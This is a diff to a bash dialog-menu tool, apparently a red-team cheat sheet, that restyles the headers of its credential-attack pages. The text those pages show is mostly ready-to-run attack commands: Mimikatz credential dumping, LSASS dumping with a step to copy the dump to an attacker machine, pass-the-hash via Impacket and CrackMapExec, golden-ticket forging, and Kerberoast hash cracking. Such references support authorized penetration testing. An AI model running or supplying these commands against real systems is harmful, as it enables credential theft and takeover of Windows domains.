@@ -5,13 +5,13 @@ red_creds() {
     while true; do
         local c
         c=$(dialog --backtitle "$(backtitle)" \
-            --title "  🔑 RED — Credentials  " \
-            --menu "\n  Credential Attacks:\n" 18 65 5 \
-            "1" "  🎭  Mimikatz — Credential dumping" \
-            "2" "  🗝️   LSASS — Dump techniques" \
-            "3" "  🔄  Pass-the-Hash / Pass-the-Ticket" \
-            "4" "  ☕  Kerberoasting" \
-            "5" "  🍯  AS-REP Roasting" \
+            --title " Red team: credentials " \
+            --menu "\n  Choose one:\n" 18 65 5 \
+            "1" "Mimikatz: credential dumping" \
+            "2" "LSASS: dump techniques" \
+            "3" "Pass the hash, pass the ticket" \
+            "4" "Kerberoasting" \
+            "5" "AS-REP roasting" \
             3>&1 1>&2 2>&3) || return 0
         case "$c" in
             1) _red_mimikatz ;;
@@ -23,10 +23,8 @@ red_creds() {
     done
 }
 
-_red_mimikatz() { show_page "Mimikatz — Credential Dumping" \
-"═══════════════════════════════════════════════════════════════
-  Mimikatz — Credential Dumping                        [RED]
-═══════════════════════════════════════════════════════════════
+_red_mimikatz() { show_page "Mimikatz: credential dumping" \
+"  Mimikatz: credential dumping
 
   LOGON PASSWORDS (plaintext if available)
     mimikatz# sekurlsa::logonpasswords
@@ -70,14 +68,12 @@ _red_mimikatz() { show_page "Mimikatz — Credential Dumping" \
   MORE INFO
     https://book.hacktricks.xyz/windows-hardening/stealing-credentials/credentials-mimikatz"; }
 
-_red_lsass() { show_page "LSASS Dump Techniques" \
-"═══════════════════════════════════════════════════════════════
-  LSASS Dump Techniques                                [RED]
-═══════════════════════════════════════════════════════════════
+_red_lsass() { show_page "LSASS dump techniques" \
+"  LSASS dump techniques
 
   TASK MANAGER (GUI)
-    1. Open Task Manager → Details
-    2. Right-click lsass.exe → Create dump file
+    1. Open Task Manager > Details
+    2. Right-click lsass.exe > Create dump file
     3. Copy lsass.dmp to attacker machine
 
   PROCDUMP (Sysinternals)
@@ -104,23 +100,21 @@ _red_lsass() { show_page "LSASS Dump Techniques" \
     # pip install pypykatz
     # pypykatz lsa minidump lsass.dmp"; }
 
-_red_pth() { show_page "Pass-the-Hash & Pass-the-Ticket" \
-"═══════════════════════════════════════════════════════════════
-  Pass-the-Hash & Pass-the-Ticket                      [RED]
-═══════════════════════════════════════════════════════════════
+_red_pth() { show_page "Pass the hash, pass the ticket" \
+"  Pass the hash, pass the ticket
 
-  PASS-THE-HASH — Mimikatz
+  PASS-THE-HASH: Mimikatz
     mimikatz# sekurlsa::pth \\
       /user:<USER> /domain:<DOMAIN> \\
       /ntlm:<NTLM_HASH> /run:cmd.exe
 
-  PASS-THE-HASH — Impacket
+  PASS-THE-HASH: Impacket
     # wmiexec.py -hashes :<NTLM> <DOMAIN>/<USER>@<IP>
     # psexec.py -hashes :<NTLM> <DOMAIN>/<USER>@<IP>
     # smbexec.py -hashes :<NTLM> <DOMAIN>/<USER>@<IP>
     # secretsdump.py -hashes :<NTLM> <DOMAIN>/<USER>@<IP>
 
-  PASS-THE-HASH — CrackMapExec
+  PASS-THE-HASH: CrackMapExec
     # crackmapexec smb <IP> -u <USER> -H <NTLM_HASH>
     # crackmapexec smb <RANGE> -u Administrator \\
       -H <NTLM_HASH> --local-auth
@@ -143,16 +137,14 @@ _red_pth() { show_page "Pass-the-Hash & Pass-the-Ticket" \
     # Use ticket
     dir \\\\<TARGET>\\C\$
 
-  PASS-THE-TICKET — Impacket
+  PASS-THE-TICKET: Impacket
     # ticketer.py -nthash <KRBTGT_HASH> \\
       -domain-sid <SID> -domain <DOMAIN> <USER>
     # export KRB5CCNAME=<USER>.ccache
     # psexec.py -k -no-pass <DOMAIN>/<USER>@<TARGET>"; }
 
 _red_kerberoast() { show_page "Kerberoasting" \
-"═══════════════════════════════════════════════════════════════
-  Kerberoasting                                        [RED]
-═══════════════════════════════════════════════════════════════
+"  Kerberoasting
 
   WHAT IS IT?
     Request service tickets (TGS) for accounts with SPNs.
@@ -193,10 +185,8 @@ _red_kerberoast() { show_page "Kerberoasting" \
     # hashcat -m 13100 hashes.txt rockyou.txt
     # john --format=krb5tgs hashes.txt --wordlist=rockyou.txt"; }
 
-_red_asrep() { show_page "AS-REP Roasting" \
-"═══════════════════════════════════════════════════════════════
-  AS-REP Roasting                                      [RED]
-═══════════════════════════════════════════════════════════════
+_red_asrep() { show_page "AS-REP roasting" \
+"  AS-REP roasting
 
   WHAT IS IT?
     Accounts with \"Do not require Kerberos preauthentication\"
